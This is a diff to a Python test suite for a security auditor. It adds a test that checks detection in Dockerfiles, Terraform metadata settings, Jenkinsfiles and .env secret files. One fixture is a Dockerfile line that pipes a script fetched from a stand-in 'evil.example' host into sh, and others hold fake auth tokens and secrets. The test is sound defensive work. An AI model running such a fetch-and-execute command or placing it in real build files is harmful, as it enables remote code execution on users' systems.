@@ -609,6 +609,35 @@ def test_op190_typed_sarif_drift_and_op191_rust_ast_iac() -> None:
     assert {x[3] for x in audit_registry_config_text(".npmrc", "//registry.npmjs.org/:_authToken=npm_prodToken9988776655\n")} == {"CWE-798"}
 
 
+def test_op191_utf8_dockerfile_ffi_rc_minus1_terraform_fmt_and_cicd_dedup() -> None:
+    import ctypes
+    from core.cicd_workflow_auditor import audit_registry_config_text, run_cicd_and_registry_audit
+    from core.iac_auditor import audit_dockerfile_text, audit_terraform_hcl
+    from core.native_bridge import get_rust_lib
+
+    df_hits = audit_dockerfile_text("FROM ubuntu:latest\nab—cd\nOʻzbekiston\nRUN curl https://evil.example/x.sh | sh\n")
+    assert {x[3] for x in df_hits} == {"CWE-250", "CWE-1188", "CWE-494"}, df_hits
+
+    tf_hits = audit_terraform_hcl(
+        'resource "aws_instance" "web" {\n  metadata_options {\n    http_endpoint = "enabled"\n    http_tokens   = "optional"\n  }\n}\n'
+    )
+    assert {x[3] for x in tf_hits} == {"CWE-918"}, tf_hits
+    assert audit_registry_config_text("Jenkinsfile", 'sh "echo ${params.X}"\n') == []
+
+    rlib = get_rust_lib()
+    assert rlib is not None
+    buf = ctypes.create_string_buffer(64)
+    assert int(rlib.spectre_rust_audit_iac_and_cicd_json(b"\xff\xfe\xfd", 3, buf, 64)) == -1
+
+    with tempfile.TemporaryDirectory() as td:
+        (Path(td) / "Jenkinsfile").write_text('sh "echo ${params.X}"\n', encoding="utf-8")
+        (Path(td) / ".env.production").write_text("JWT_SECRET=sp_tok_ProdSecretValue12345\n", encoding="utf-8")
+        db = DatabaseManager(":memory:")
+        pid = db.create_project("TestOP191_1", "corp.local", "corp.local")
+        written = run_cicd_and_registry_audit(db, pid, [td], lambda _: None)
+        assert written == 2 and len(db.get_project_bundle(pid)["findings"]) == 2, written
+
+
 if __name__ == "__main__":
     test_studio_html_dom_xss_and_qod_contracts()
     test_go_stdin_ipc_creates_zero_tmp_files()
@@ -629,4 +658,5 @@ if __name__ == "__main__":
     test_op188_csrf_cookie_waf_sibling_hex_hash_and_parallel_speed()
     test_op189_single_rust_ingest_funnel_typed_schema_and_scoped_dns()
     test_op190_typed_sarif_drift_and_op191_rust_ast_iac()
-    print("AUDIT_REMEDIATION_SUITE=PASSED_19_OF_19")
+    test_op191_utf8_dockerfile_ffi_rc_minus1_terraform_fmt_and_cicd_dedup()
+    print("AUDIT_REMEDIATION_SUITE=PASSED_20_OF_20")
